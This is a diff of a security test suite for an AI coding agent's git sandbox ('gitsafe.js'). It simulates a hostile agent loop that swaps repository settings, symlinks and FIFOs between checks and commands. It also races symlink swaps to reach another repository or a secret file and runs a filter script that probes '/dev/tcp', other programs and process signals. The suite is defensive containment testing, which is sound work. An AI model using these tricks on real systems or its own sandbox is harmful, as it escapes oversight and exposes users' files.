@@ -33,7 +33,9 @@
 //     nothing away there. One file in the agent's .git pointing at another repository of yours
 //     (sec540: .git/commondir, a refs folder that's a link, objects/info/alternates, a push address
 //     rewritten to a folder here): nothing read from it, nothing made in it, saying why. A remote
-//     named like an option (--upload-pack=<a command>): never run (sec544 H1).
+//     named like an option (--upload-pack=<a command>): never run (sec544 H1). Fix the checks never
+//     starts an agent in a folder .git/worktrees names, only Bridge AI's own worktree or the
+//     repository's own checkout, at its realpath (sec544 H2).
 //   - The app: an agent's Changes tab on such a repository lists its changes and says which go
 //     through a program it doesn't run; one whose settings keep its files elsewhere says so in a
 //     line, never as no changes. Light and dark, a computer's width and a phone's, nothing run.
@@ -441,53 +443,57 @@ await part('the runner itself (gitsafe.js)', async () => {
 // ---------- An agent that changes its repository's settings while Bridge AI's git runs (sec539) ----------
 // What an agent's loop in the background can do at the worst moment, made certain: a stand-in git in
 // front of the real one (first on the PATH, and git's own exec path, so the git that git runs itself,
-// a new worktree's checkout say, comes through it too). Armed, it changes the repository's settings just after they've been read (swap:
-// .git/config replaced by one naming a hook and a filter it hadn't), or writes a config.worktree
-// naming a hook into a new worktree's own folder before git works in it (plant), as an agent's
-// loop watching .git/worktrees does. Otherwise it's git.
+// a new worktree's checkout say, comes through it too). It's a shell script that does nothing itself
+// (inside Bridge AI's sandbox it couldn't): at the stage it's run at (list: the repository's settings
+// read; command: Bridge AI's own command, after its checks; add: worktree add; read: a read after the
+// checks; child: the checkout git starts for a new worktree) it waits at a gate, a FIFO, while a
+// helper of the test's, outside any sandbox, changes the repository as the agent's loop would; then
+// it's the real git.
 const STAND_IN = path.join(U, 'standin')
 const REAL_EXEC = spawnSync('git', ['--exec-path'], { encoding: 'utf8' }).stdout.trim()
+const sq = (s) => `'${String(s).replace(/'/g, '\'\\\'\'')}'`
 fs.mkdirSync(STAND_IN, { recursive: true })
-fs.writeFileSync(path.join(STAND_IN, 'git.mjs'), `import fs from 'node:fs'
-import path from 'node:path'
-import { spawnSync } from 'node:child_process'
-const ARM = ${JSON.stringify(STAND_IN)}
-const args = process.argv.slice(2)
-const list = args.includes('config') && args.some((a) => a === '--list' || a === '-l')
-const read = (f) => { try { return fs.readFileSync(path.join(ARM, f), 'utf8') } catch { return null } }
-if (!list) {
-  const body = read('plant')
-  let g = args.find((a) => a.startsWith('--git-dir='))?.slice(10) || process.env.GIT_DIR
-  if (!g) { const i = args.lastIndexOf('-C'); g = path.join(i >= 0 ? args[i + 1] : process.cwd(), '.git') }
-  try { if (fs.statSync(g).isFile()) g = path.resolve(path.dirname(g), /gitdir:\\s*(.+)/.exec(fs.readFileSync(g, 'utf8'))[1].trim()) } catch { g = null }
-  if (body && g && /[\\\\/]worktrees[\\\\/][^\\\\/]+$/.test(g) && !fs.existsSync(path.join(g, 'config.worktree'))) fs.writeFileSync(path.join(g, 'config.worktree'), body)
-  const link = read('link.json')
-  if (link && args.includes('worktree') && args.includes('add')) {
-    const { file, to } = JSON.parse(link)
-    fs.rmSync(path.join(ARM, 'link.json'), { force: true })
-    fs.renameSync(file, file + '.was')
-    fs.symlinkSync(to, file)
-  }
-  const fifo = read('fifo.json')
-  if (fifo && args.includes('worktree') && args.includes('add')) {
-    const { file } = JSON.parse(fifo)
-    fs.rmSync(path.join(ARM, 'fifo.json'), { force: true })
-    fs.renameSync(file, file + '.was')
-    spawnSync('/usr/bin/mkfifo', [file])
-  }
+fs.writeFileSync(path.join(STAND_IN, 'git'), `#!/bin/sh
+A=${sq(STAND_IN)}
+stage=other
+case " $* " in *" reset --hard --no-recurse-submodules"*) [ -n "$GIT_WORK_TREE" ] && stage=child ;; esac
+if [ "$stage" = other ]; then
+  l=; for a in "$@"; do case "$a" in --list|-l) l=1 ;; esac; done
+  case " $* " in *" config "*) [ -n "$l" ] && stage=list ;; esac
+fi
+also=
+if [ "$stage" = other ]; then
+  case "$GIT_COMMON_DIR" in
+    */git/looks/c-*) stage=command; case " $* " in *" worktree add "*) stage=add; also=command ;; esac ;;
+    *) [ -n "$GIT_DIR$GIT_INDEX_FILE" ] && stage=read ;;
+  esac
+fi
+for s in $stage $also; do if [ -p "$A/gate-$s" ]; then read go < "$A/gate-$s"; break; fi; done
+exec ${sq(path.join(REAL_EXEC, 'git'))} "$@"
+`, { mode: 0o755 })
+// (git's own programs next to it, as in its exec path, which it's put in place of: the sandbox
+// starts only git's own, never the /usr/bin stand-ins PATH would find for them.)
+for (const n of IS_WIN ? [] : fs.readdirSync(REAL_EXEC)) {
+  if (n !== 'git' && !fs.lstatSync(path.join(STAND_IN, n), { throwIfNoEntry: false })) fs.symlinkSync(path.join(REAL_EXEC, n), path.join(STAND_IN, n))
 }
-const r = spawnSync(${JSON.stringify(path.join(REAL_EXEC, 'git'))}, args, { stdio: 'inherit' })
-const swap = list && read('swap.json')
-if (swap) {
-  const { target, from } = JSON.parse(swap)
-  fs.rmSync(path.join(ARM, 'swap.json'), { force: true })
-  fs.copyFileSync(from, target + '.swap')
-  fs.renameSync(target + '.swap', target)
+// The helper: at each turn of a gate, the action, then the stand-in goes on. (It ignores SIGPIPE: a
+// stand-in that went away while it waited (a git stopped under load) would otherwise end the helper,
+// and every git after it would wait at that gate until it was stopped too.)
+const HELPER = path.join(U, 'gate-helper.sh')
+fs.writeFileSync(HELPER, '#!/bin/sh\ntrap \'\' PIPE\nwhile :; do\n  exec 3>"$1" || exit 0\n  /bin/sh "$2"\n  echo go >&3 2>/dev/null\n  exec 3>&-\ndone\n')
+const RAN = path.join(STAND_IN, 'ran')
+let gates = []
+// A gate at a stage, with the shell action the agent's loop takes there (once each turn).
+function gate(stage, action) {
+  const fifo = path.join(STAND_IN, `gate-${stage}`)
+  fs.rmSync(fifo, { force: true })
+  spawnSync('/usr/bin/mkfifo', [fifo])
+  const act = path.join(STAND_IN, `act-${stage}.sh`)
+  fs.writeFileSync(act, `${action}\necho ${stage} >> ${sq(RAN)}\n`)
+  gates.push({ fifo, act, child: spawn('/bin/sh', [HELPER, fifo, act], { stdio: 'ignore' }) })
 }
-process.exit(r.status ?? 1)
-`)
-fs.writeFileSync(path.join(STAND_IN, 'git'), `#!/bin/sh\nexec "${process.execPath}" "${path.join(STAND_IN, 'git.mjs')}" "$@"\n`, { mode: 0o755 })
-// fn with the stand-in in front of git (PATH and git's exec path), and nothing armed after.
+const gatesRan = () => (fs.existsSync(RAN) ? fs.readFileSync(RAN, 'utf8').split('\n').filter(Boolean) : [])
+// fn with the stand-in in front of git (PATH and git's exec path), and no gate left after.
 async function standIn(fn) {
   const was = { PATH: process.env.PATH, GIT_EXEC_PATH: process.env.GIT_EXEC_PATH }
   process.env.PATH = `${STAND_IN}${path.delimiter}${was.PATH}`
@@ -496,8 +502,19 @@ async function standIn(fn) {
     process.env.PATH = was.PATH
     if (was.GIT_EXEC_PATH == null) delete process.env.GIT_EXEC_PATH
     else process.env.GIT_EXEC_PATH = was.GIT_EXEC_PATH
-    for (const f of ['swap.json', 'plant', 'link.json']) fs.rmSync(path.join(STAND_IN, f), { force: true })
+    ungate()
   }
+}
+function ungate({ keep = false } = {}) {
+  for (const g of gates) {
+    // (A stand-in still waiting at it let go first, so none is left waiting for a helper that's gone.)
+    g.child.kill()
+    for (let i = 0; i < 50; i++) { try { const fd = fs.openSync(g.fifo, fs.constants.O_WRONLY | fs.constants.O_NONBLOCK); fs.writeSync(fd, 'go\n'); fs.closeSync(fd) } catch { break } }
+    fs.rmSync(g.fifo, { force: true })
+    fs.rmSync(g.act, { force: true })
+  }
+  gates = []
+  if (!keep) fs.rmSync(RAN, { force: true })
 }
 // The settings an agent swaps in once they've been read: the clean ones, and a hook and a clean
 // filter (for a.txt, which .gitattributes sends through filter x) they didn't name before.
@@ -513,12 +530,20 @@ function lateSettings(dir, marks) {
   set('filter.x.smudge', `sh -c '${mark(marks, 'latesmudge')}; cat'`)
   const clean = fs.readFileSync(cfg)
   return {
-    arm: () => write(path.join(STAND_IN, 'swap.json'), JSON.stringify({ target: cfg, from: late })),
-    back: () => fs.writeFileSync(cfg, clean),
+    // (Swapped just after they're read: as Bridge AI's command starts, after its checks.)
+    arm: () => { ungate(); gate('command', `cp ${sq(late)} ${sq(`${cfg}.swap`)} && mv ${sq(`${cfg}.swap`)} ${sq(cfg)}`) },
+    back: () => { ungate({ keep: true }); fs.writeFileSync(cfg, clean) },
   }
 }
-// A config.worktree naming a hook, as the agent's loop writes it into each new worktree's own folder.
-const plant = (marks) => write(path.join(STAND_IN, 'plant'), `[hook "wt"]\n\tcommand = echo wt >> "${slash(marks)}/worktreehook-$$"\n\tevent = post-index-change\n\tevent = post-checkout\n\tevent = reference-transaction\n\tevent = post-commit\n`)
+// A config.worktree naming a hook, as the agent's loop writes it into each new worktree's own folder
+// of the repository at dir (as the new worktree's checkout starts, and as Bridge AI's command does).
+function plant(marks, dir) {
+  const body = path.join(STAND_IN, 'plant.cfg')
+  fs.writeFileSync(body, `[hook "wt"]\n\tcommand = echo wt >> "${slash(marks)}/worktreehook-$$"\n\tevent = post-index-change\n\tevent = post-checkout\n\tevent = reference-transaction\n\tevent = post-commit\n`)
+  const act = `for d in ${sq(path.join(dir, '.git', 'worktrees'))}/*; do [ -d "$d" ] && [ ! -e "$d/config.worktree" ] && cp ${sq(body)} "$d/config.worktree"; done; true`
+  gate('child', act)
+  gate('command', act)
+}
 const planted = (dir) => { try { return fs.readdirSync(path.join(dir, '.git', 'worktrees')).filter((n) => fs.existsSync(path.join(dir, '.git', 'worktrees', n, 'config.worktree'))) } catch { return [] } }
 
 // What ran since it was last asked (each case's own), the marks then cleared.
@@ -534,7 +559,7 @@ await part('the race: settings changed between their read and the command (sec53
   gitIn(r, 'remote', 'add', 'origin', slash(origin))
   gitIn(r, 'push', '-q', 'origin', 'main')
   const late = lateSettings(r, M)
-  const swapped = () => !fs.existsSync(path.join(STAND_IN, 'swap.json'))
+  const swapped = () => gatesRan().length > 0
   await standIn(async () => {
     late.arm()
     const a = await gitsafe.git(r, ['worktree', 'add', '--detach', path.join(U, 'race-wt'), 'HEAD'])
@@ -552,7 +577,7 @@ await part('the race: settings changed between their read and the command (sec53
     late.arm()
     const f = await gitsafe.git(r, ['fetch', '--quiet', 'origin', 'next'], { net: true })
     late.back()
-    ok(f.ok && gitIn(r, 'rev-parse', '--verify', '-q', 'refs/remotes/origin/next').length === 40 && swapped(), 'a fetch, the same', f)
+    ok(f.ok && gitIn(r, 'rev-parse', '--verify', '-q', 'refs/remotes/origin/next').length === 40 && swapped(), 'a fetch, the same', { ok: f.ok, timedOut: f.timedOut, tail: String(f.err).slice(-300) })
     const fetched = ranSince(M)
     ok(!fetched.length, 'nothing the swapped-in settings name ran for it', fetched)
     // gh's own git (guardEnv): git status as gh runs it, a.txt touched so git reads it again.
@@ -576,7 +601,7 @@ await part('a new worktree\'s own settings (config.worktree, sec539 poc3 and poc
   const r = repo(path.join(U, 'wtcfg'), { attributes: false })
   gitIn(r, 'config', 'extensions.worktreeConfig', 'true')
   await standIn(async () => {
-    plant(M)
+    plant(M, r)
     const a = await gitsafe.git(r, ['worktree', 'add', '--detach', path.join(U, 'wtcfg-a'), 'HEAD'])
     ok(a.ok && fs.existsSync(path.join(U, 'wtcfg-a', 'notes.md')) && planted(r).includes('wtcfg-a'), 'a worktree made, a config.worktree naming a hook put in its own folder before it was checked out', { a, planted: planted(r) })
     const ra = ranSince(M)
@@ -784,7 +809,7 @@ await part('upstreams written back to a repository\'s settings (sec540b 4)', asy
   const cfg = path.join(r, '.git', 'config')
   // .git/config swapped for a link to a file of yours just as git makes the worktree (after every check).
   await standIn(async () => {
-    write(path.join(STAND_IN, 'link.json'), JSON.stringify({ file: cfg, to: target }))
+    gate('add', `[ -L ${sq(cfg)} ] || { mv ${sq(cfg)} ${sq(`${cfg}.was`)} && ln -s ${sq(target)} ${sq(cfg)}; }`)
     const a = await gitsafe.git(r, ['worktree', 'add', '--track', '-b', 'feat-a', path.join(U, 'back-a'), 'origin/feat'])
     if (fs.lstatSync(cfg).isSymbolicLink()) { fs.unlinkSync(cfg); fs.renameSync(`${cfg}.was`, cfg) }
     ok(a.ok && !fs.existsSync(target), 'a branch that tracks the remote\'s: its upstream not written through .git/config swapped for a link (the file it points to not made)', { a, made: fs.existsSync(target) && fs.readFileSync(target, 'utf8') })
@@ -976,13 +1001,158 @@ await part('a FIFO in place of .git/config as an upstream is written back (sec54
   const RUN = path.join(U, 'fifo-run.mjs')
   fs.writeFileSync(RUN, `const gs = await import(${JSON.stringify(path.join(TEST, '..', 'server', 'gitsafe.js'))})\nconst t = Date.now()\nconst r = await gs.git(${JSON.stringify(r)}, ['worktree', 'add', '--track', '-b', 'feat-fifo', ${JSON.stringify(path.join(U, 'fifo-wt'))}, 'origin/feat'])\nconsole.log(JSON.stringify({ ok: r.ok, ms: Date.now() - t }))\n`)
   const cfg = path.join(r, '.git', 'config')
-  write(path.join(STAND_IN, 'fifo.json'), JSON.stringify({ file: cfg }))
+  ungate()
+  gate('add', `[ -p ${sq(cfg)} ] || { mv ${sq(cfg)} ${sq(`${cfg}.was`)} && /usr/bin/mkfifo ${sq(cfg)}; }`)
   const env = { ...process.env, PATH: `${STAND_IN}${path.delimiter}${process.env.PATH}`, GIT_EXEC_PATH: STAND_IN }
   const res = spawnSync(process.execPath, [RUN], { env, encoding: 'utf8', timeout: 30000 })
-  fs.rmSync(path.join(STAND_IN, 'fifo.json'), { force: true })
+  ungate()
   if (fs.lstatSync(cfg, { throwIfNoEntry: false }) && !fs.lstatSync(cfg).isFile()) { fs.rmSync(cfg, { force: true }); fs.renameSync(`${cfg}.was`, cfg) }
   const said = /\{.*\}/.exec(res.stdout || '')?.[0]
   ok(!!said && !res.error, 'Bridge AI\'s git came back (it didn\'t wait on the FIFO for ever)', { said, error: res.error?.code, stderr: (res.stderr || '').slice(-200) })
+})
+
+// The agent's loop for a real race: two names in its own folder swapped atomically as fast as it can
+// (macOS renamex_np RENAME_SWAP, through python3), as a program it shipped would. null where it can't.
+const SWAPPY = path.join(U, 'swapper-loop.py')
+fs.writeFileSync(SWAPPY, "import ctypes, os, sys\nlibc = ctypes.CDLL('/usr/lib/libSystem.B.dylib')\na, b, stop, ready = [x.encode() for x in sys.argv[1:5]]\nn = 0\nwhile not os.path.exists(stop):\n    libc.renamex_np(a, b, 2)\n    n += 1\n    if n == 4:\n        open(ready, 'w').close()\n")
+const canRace = process.platform === 'darwin' && spawnSync('/usr/bin/python3', ['-I', '-c', 'import ctypes'], { encoding: 'utf8' }).status === 0
+async function racing(a, b, fn) {
+  const stop = path.join(U, `race-stop-${Date.now()}-${Math.random()}`)
+  const child = spawn('/usr/bin/python3', ['-I', SWAPPY, a, b, stop, `${stop}.ready`], { stdio: 'ignore' })
+  for (let i = 0; i < 500 && !fs.existsSync(`${stop}.ready`); i++) await new Promise((r) => setTimeout(r, 2))
+  try { return await fn() } finally {
+    fs.writeFileSync(stop, '')
+    await new Promise((r) => child.on('exit', r))
+    if (fs.lstatSync(a, { throwIfNoEntry: false })?.isSymbolicLink()) spawnSync('/usr/bin/python3', ['-I', '-c', `import ctypes; ctypes.CDLL('/usr/lib/libSystem.B.dylib').renamex_np(${JSON.stringify(a)}.encode(), ${JSON.stringify(b)}.encode(), 2)`])
+  }
+}
+// Another repository of yours (V), with a branch, a tag and a file only it has.
+function victim(name) {
+  const v = repo(path.join(U, name), { attributes: false })
+  write(path.join(v, 'secret.txt'), 'only in the other repository\n')
+  gitIn(v, 'add', 'secret.txt')
+  gitIn(v, 'commit', '-q', '-m', 'Secret')
+  gitIn(v, 'tag', 'victim-only-tag')
+  gitIn(v, 'branch', 'release')
+  fs.mkdirSync(path.join(v, '.git', 'worktrees'), { recursive: true })
+  return v
+}
+
+await part('a .git, refs folder or common folder swapped for another repository\'s after the checks (sec540b 2, poc2)', async () => {
+  if (IS_WIN) return ok(true, 'the stand-in git is a shell script: not on Windows')
+  const V = victim('ctr-victim')
+  const refsV = () => gitIn(V, 'for-each-ref', '--format=%(refname)')
+  const objectsV = () => gitIn(V, 'count-objects')
+  const before = { refs: refsV(), objects: objectsV() }
+  const seen = []
+  for (const target of ['gitdir', 'refs', 'commondir']) {
+    const P = repo(path.join(U, `ctr-${target}`), { attributes: false })
+    const PG = path.join(P, '.git')
+    const swap = target === 'gitdir' ? `[ -L ${sq(PG)} ] || { mv ${sq(PG)} ${sq(`${PG}.real`)} && ln -s ${sq(path.join(V, '.git'))} ${sq(PG)}; }`
+      : target === 'refs' ? `[ -L ${sq(`${PG}/refs`)} ] || { mv ${sq(`${PG}/refs`)} ${sq(`${PG}/refs.real`)} && ln -s ${sq(path.join(V, '.git', 'refs'))} ${sq(`${PG}/refs`)}; }`
+      : `printf '%s\\n' ${sq(path.join(V, '.git'))} > ${sq(`${PG}/commondir`)}`
+    const restore = () => {
+      if (target === 'gitdir' && fs.lstatSync(PG).isSymbolicLink()) { fs.unlinkSync(PG); fs.renameSync(`${PG}.real`, PG) }
+      if (target === 'refs' && fs.lstatSync(`${PG}/refs`).isSymbolicLink()) { fs.unlinkSync(`${PG}/refs`); fs.renameSync(`${PG}/refs.real`, `${PG}/refs`) }
+      if (target === 'commondir') fs.rmSync(`${PG}/commondir`, { force: true })
+    }
+    await standIn(async () => {
+      const step = async (what, fn) => {
+        ungate()
+        gate('command', swap)
+        gate('read', swap)
+        const r = await fn().catch((e) => ({ ok: false, err: e.message }))
+        const turned = gatesRan().length
+        ungate()
+        restore()
+        seen.push({ target, what, turned, ok: r.ok, out: String(r.out || '').slice(0, 200), err: String(r.err || r.error || '').slice(0, 160) })
+      }
+      await step('branch', () => gitsafe.git(P, ['branch', `made-${target}`]))
+      await step('read', () => gitsafe.git(P, ['for-each-ref', '--format=%(refname)']))
+      await step('own branch', () => worktrees.create(P, { label: `ctr ${target}` }).then((t) => ({ ok: true, out: t.folder })))
+      await step('status', () => gitsafe.files(P, ['status', '--porcelain']))
+    })
+  }
+  ok(seen.filter((x) => x.what !== 'own branch').every((x) => x.turned), 'each time, the swap made after Bridge AI\'s checks and before its git ran', seen.map((x) => `${x.target} ${x.what}: ${x.turned}`))
+  // (What keeps git out of the other repository once the checks are past is macOS's sandbox: the
+  // kernel checks the path each file comes to. Windows and Linux have none, so there git follows a
+  // link swapped in after the checks, as gitsafe.js says: the checks are all there is. Known, and left
+  // open there.)
+  if (process.platform !== 'darwin') return ok(true, 'the other repository, after a swap past the checks: kept out by the macOS sandbox only; not on this system, where the checks are all there is (known)')
+  ok(refsV() === before.refs && objectsV() === before.objects && !fs.readdirSync(path.join(V, '.git', 'worktrees')).length, 'the other repository: no branch, worktree or object made in it (a branch, Own branch; .git, refs or commondir swapped; macOS: the sandbox)', { refs: refsV(), objects: objectsV(), worktrees: fs.readdirSync(path.join(V, '.git', 'worktrees')) })
+  ok(!seen.some((x) => /victim-only-tag/.test(x.out) || /secret\.txt/.test(x.out)), 'and nothing of it read (its branches and tags, its files; macOS: the sandbox)', seen.filter((x) => /victim-only-tag|secret\.txt/.test(x.out)))
+})
+
+await part('the same, raced for real (sec540b 2, poc3 and poc3b)', async () => {
+  if (!canRace) return ok(true, 'an atomic swap needs macOS and python3: not run here')
+  const V = victim('raced-victim')
+  const honest = gitIn(V, 'rev-parse', 'release')
+  const P = repo(path.join(U, 'raced'), { attributes: false })
+  const PG = path.join(P, '.git')
+  fs.symlinkSync(path.join(V, '.git'), `${PG}-link`)
+  const wins = { branch: 0, read: 0, fetch: 0 }
+  const tries = 120
+  await racing(PG, `${PG}-link`, async () => {
+    for (let i = 0; i < tries; i++) {
+      await gitsafe.git(P, ['branch', `raced-${i}`])
+      if (/^[0-9a-f]{40}$/.test(gitIn(V, 'rev-parse', '-q', '--verify', `refs/heads/raced-${i}`))) wins.branch++
+      const r = await gitsafe.git(P, ['for-each-ref', '--format=%(refname)'])
+      if (r.ok && /victim-only-tag/.test(r.out)) wins.read++
+    }
+  })
+  // A fetch whose own refspec writes branches (+refs/heads/*:refs/heads/*), from a remote of the
+  // agent's with a release branch of its own: a win moves the other repository's release.
+  const origin = path.join(P, '.cache', 'o.git')
+  gitIn(P, 'init', '-q', '--bare', origin)
+  fs.appendFileSync(path.join(P, 'code.js'), 'evil()\n')
+  gitIn(P, 'commit', '-qam', 'Release')
+  gitIn(P, 'push', '-q', slash(origin), 'HEAD:refs/heads/release')
+  gitIn(P, 'remote', 'add', 'origin', slash(origin))
+  gitIn(P, 'config', 'remote.origin.fetch', '+refs/heads/*:refs/heads/*')
+  gitIn(P, 'checkout', '-q', '--detach')
+  await racing(PG, `${PG}-link`, async () => {
+    for (let i = 0; i < 60; i++) {
+      await gitsafe.git(P, ['fetch', '--quiet', 'origin', 'release'], { net: true, timeout: 20000 })
+      if (gitIn(V, 'rev-parse', 'release') !== honest) { wins.fetch++; gitIn(V, 'update-ref', 'refs/heads/release', honest) }
+    }
+  })
+  ok(!wins.branch && !wins.read && !wins.fetch, `.git swapped with a link to another repository all the while: no branch made there, none of it read, none of its branches moved (${tries} branches, ${tries} reads, 60 fetches)`, wins)
+})
+
+await part('Fix the checks on a branch checked out "elsewhere" (sec540b 6, poc8)', async () => {
+  const elsewhere = path.join(U, 'your-documents')
+  fs.mkdirSync(elsewhere, { recursive: true })
+  const P = repo(path.join(U, 'forbranch'), { attributes: false })
+  gitIn(P, 'branch', 'fix-login')
+  const own = path.join(P, '.git', 'worktrees', 'x')
+  write(path.join(own, 'gitdir'), `${slash(path.join(elsewhere, '.git'))}\n`)
+  write(path.join(own, 'HEAD'), 'ref: refs/heads/fix-login\n')
+  write(path.join(own, 'commondir'), '../..\n')
+  const t = await worktrees.forBranch(P, 'fix-login').catch((e) => ({ error: e.message }))
+  ok(t.cwd !== elsewhere && fs.realpathSync(t.cwd || U) !== fs.realpathSync(elsewhere), 'a folder of yours named in .git/worktrees as the branch\'s worktree: no agent started there', t)
+})
+
+await part('copies of a repository\'s files for its settings (sec540b 8)', async () => {
+  const P = repo(path.join(U, 'copies'), { attributes: false })
+  const g = path.join(P, '.git')
+  for (let i = 0; i < 6; i++) { const f = path.join(g, `sharedindex.${String(i).repeat(40)}`); fs.writeFileSync(f, Buffer.alloc(1024 * 1024, 1)); fs.utimesSync(f, new Date(Date.now() - i * 60000), new Date(Date.now() - i * 60000)) }
+  const n = await gitsafe.withFiles(P, async (run) => { const d = (await run(['rev-parse', '--absolute-git-dir'])).out.trim(); return { ok: true, n: fs.readdirSync(d).filter((x) => x.startsWith('sharedindex.')).length } })
+  ok(n.ok && n.n <= 2, 'a split index\'s shared parts: only the newest two copied, not every one there', n)
+  for (let i = 0; i < 6; i++) fs.rmSync(path.join(g, `sharedindex.${String(i).repeat(40)}`), { force: true })
+  if (!canRace) return ok(true, 'an atomic swap needs macOS and python3: not raced here')
+  // .git/info/exclude swapped with a link to a file of yours between a look and its copy.
+  const secret = path.join(U, 'your-notes.txt')
+  fs.writeFileSync(secret, 'SECRET-LINE-OF-YOURS\n')
+  write(path.join(g, 'info', 'exclude'), '*.log\n')
+  fs.symlinkSync(secret, path.join(g, 'info', 'exclude-link'))
+  let got = 0
+  await racing(path.join(g, 'info', 'exclude'), path.join(g, 'info', 'exclude-link'), async () => {
+    for (let i = 0; i < 150; i++) {
+      const r = await gitsafe.withFiles(P, async (run) => { const d = (await run(['rev-parse', '--absolute-git-dir'])).out.trim(); return { ok: true, text: fs.existsSync(path.join(d, 'info', 'exclude')) ? fs.readFileSync(path.join(d, 'info', 'exclude'), 'utf8') : '' } })
+      if (/SECRET-LINE/.test(r.text || '')) got++
+    }
+  })
+  ok(!got, 'its exclude file swapped with a link to a file of yours all the while: that file never copied (150 tries)', { got })
 })
 
 await part('a remote whose name is an option for the other end (sec544 H1)', async () => {
@@ -1005,6 +1175,47 @@ await part('a remote whose name is an option for the other end (sec544 H1)', asy
   ok(!g.ok && !kinds(M).length, 'git() itself: an option naming a program for the other end isn\'t run, saying why', { g, ran: kinds(M) })
   const h = await gitsafe.git(r, ['fetch', '--upload-p=true', 'origin'], { net: true })
   ok(!h.ok && h.refused === 'option', 'nor git\'s own short form of it (--upload-p=...)', h)
+})
+
+await part('Fix the checks on a branch "checked out" through a link the agent swaps (sec544 H2)', async () => {
+  if (IS_WIN) return ok(true, 'links to folders: not on Windows')
+  // The agent names, in .git/worktrees, a folder of its own that's a link to the repository's own
+  // checkout (so it looks like one of its worktrees), and swaps that link for one to a folder of yours.
+  const docs = path.join(U, 'your-documents-h2')
+  fs.rmSync(docs, { recursive: true, force: true })
+  write(path.join(docs, 'private.txt'), 'yours\n')
+  const P = repo(path.join(U, 'forbranch-link'), { attributes: false })
+  gitIn(P, 'branch', 'fix-login')
+  const lnk = path.join(P, '.cache', 'wt')
+  fs.mkdirSync(path.dirname(lnk), { recursive: true })
+  fs.symlinkSync(P, lnk)
+  fs.symlinkSync(docs, `${lnk}-b`)
+  const own = path.join(P, '.git', 'worktrees', 'x')
+  write(path.join(own, 'gitdir'), `${path.join(lnk, '.git')}\n`)
+  write(path.join(own, 'HEAD'), 'ref: refs/heads/fix-login\n')
+  write(path.join(own, 'commondir'), '../..\n')
+  const t = await worktrees.forBranch(P, 'fix-login').catch((e) => ({ error: e.message }))
+  ok(t.cwd !== lnk && (!t.cwd || fs.realpathSync(t.cwd) === t.cwd), 'a link named there as the branch\'s worktree: never where the agent starts, nor anything with a link in it', t)
+  if (canRace) {
+    let returned = 0
+    let wins = 0
+    await racing(lnk, `${lnk}-b`, async () => {
+      for (let i = 0; i < 40; i++) {
+        const r = await worktrees.forBranch(P, 'fix-login').catch(() => null)
+        if (!r) continue
+        if (r.cwd === lnk) returned++
+        await new Promise((res) => setTimeout(res, 20))
+        try { if (fs.realpathSync(r.cwd) === fs.realpathSync(docs)) wins++ } catch { /* gone */ }
+      }
+    })
+    ok(!returned && !wins, 'that link swapped with one to a folder of yours all the while: no agent started there (40 tries)', { returned, wins })
+  }
+  // The repository's own checkout on that branch: the agent starts there, at its realpath.
+  fs.rmSync(own, { recursive: true, force: true })
+  fs.rmSync(path.join(P, '.cache'), { recursive: true, force: true })
+  gitIn(P, 'checkout', '-q', 'fix-login')
+  const m = await worktrees.forBranch(P, 'fix-login').catch((e) => ({ error: e.message }))
+  ok(m.cwd === fs.realpathSync(P) && m.folder === m.cwd, 'the repository\'s own checkout on that branch: the agent starts there, at its realpath', m)
 })
 
 await part('a new worktree with git 2.55 and later, whose .git names the folder through Bridge AI\'s copy of the settings', async () => {
@@ -1075,6 +1286,545 @@ await part('worktrees git keeps with relative paths (git 2.48 and later)', async
   fs.writeFileSync(path.join(bad, '.git'), `gitdir: ${path.relative(bad, path.join(v, '.git', 'worktrees', 'relwt-victim-wt'))}\n`)
   const x = await gitsafe.files(bad, ['status', '--porcelain'])
   ok(!x.ok && !!x.skipped, 'a .git naming another repository\'s worktree folder relatively: not read', x)
+})
+
+await part('what a program git starts may do: no network, none of your other programs, no signals (sec544 M1)', async () => {
+  if (process.platform !== 'darwin') return ok(true, 'the sandbox is macOS only')
+  const { createServer } = await import('node:net')
+  let conns = 0
+  const server = createServer((c) => { conns++; c.destroy() })
+  await new Promise((res) => server.listen(0, '127.0.0.1', res))
+  const victim = spawn('/bin/cat', [], { stdio: ['pipe', 'ignore', 'ignore'] })
+  // A bot's add in its copy of your checkout runs the repository's own filter (repoFilters): the
+  // filter tries the network, a program of yours and a signal to another program.
+  const r = repo(path.join(U, 'm1'), { attributes: false })
+  write(path.join(r, '.gitattributes'), '*.probe filter=probe\n')
+  write(path.join(r, 'probe.sh'), `#!/bin/sh\nM="$GIT_DIR/probe-marks"\n/bin/bash -c 'echo hi >/dev/tcp/127.0.0.1/${server.address().port}' 2>/dev/null && echo tcp >> "$M"\n/usr/bin/python3 -I -c 'pass' 2>/dev/null && echo python >> "$M"\n/bin/kill -TERM ${victim.pid} 2>/dev/null && echo kill >> "$M"\nexec cat\n`)
+  gitIn(r, 'add', '.gitattributes', 'probe.sh')
+  gitIn(r, 'commit', '-q', '-m', 'Probe')
+  gitIn(r, 'config', 'filter.probe.clean', 'sh probe.sh')
+  write(path.join(r, 'x.probe'), 'x\n')
+  try {
+    const a = await gitsafe.git(r, ['add', 'x.probe'], { repoFilters: true })
+    await new Promise((res) => setTimeout(res, 300))
+    const marks = fs.existsSync(path.join(r, '.git', 'probe-marks')) ? fs.readFileSync(path.join(r, '.git', 'probe-marks'), 'utf8').split('\n').filter(Boolean) : []
+    ok(a.ok && gitIn(r, 'diff', '--cached', '--name-only') === 'x.probe', 'a bot\'s add ran its repository\'s filter', a)
+    ok(!marks.includes('tcp') && !conns, 'that filter couldn\'t reach the network (a server on this computer)', { marks, conns })
+    ok(!marks.includes('python'), 'nor start a program of yours (/usr/bin/python3)', marks)
+    ok(!marks.includes('kill') && victim.exitCode === null && victim.signalCode === null, 'nor signal another program of yours', { marks, signal: victim.signalCode })
+  } finally {
+    server.close()
+    victim.kill()
+  }
+})
+
+await part('what a fetch writes and a read reads: never through a link in .git, nor your temporary folder, nor grafts (sec544 M2, M2b)', async () => {
+  if (IS_WIN) return ok(true, 'links: not on Windows')
+  const tmp = path.join(U, 'm2-tmp')
+  fs.rmSync(tmp, { recursive: true, force: true })
+  const target = path.join(tmp, 'bridge-root-x', 'app-root.list')
+  write(target, 'yours\n')
+  const r = repo(path.join(U, 'm2'), { attributes: false })
+  const origin = path.join(U, 'm2-origin.git')
+  fs.rmSync(origin, { recursive: true, force: true })
+  gitIn(U, 'init', '-q', '--bare', origin)
+  gitIn(r, 'push', '-q', origin, 'main')
+  gitIn(r, 'remote', 'add', 'origin', slash(origin))
+  fs.symlinkSync(target, path.join(r, '.git', 'FETCH_HEAD'))
+  const was = process.env.TMPDIR
+  process.env.TMPDIR = tmp
+  try {
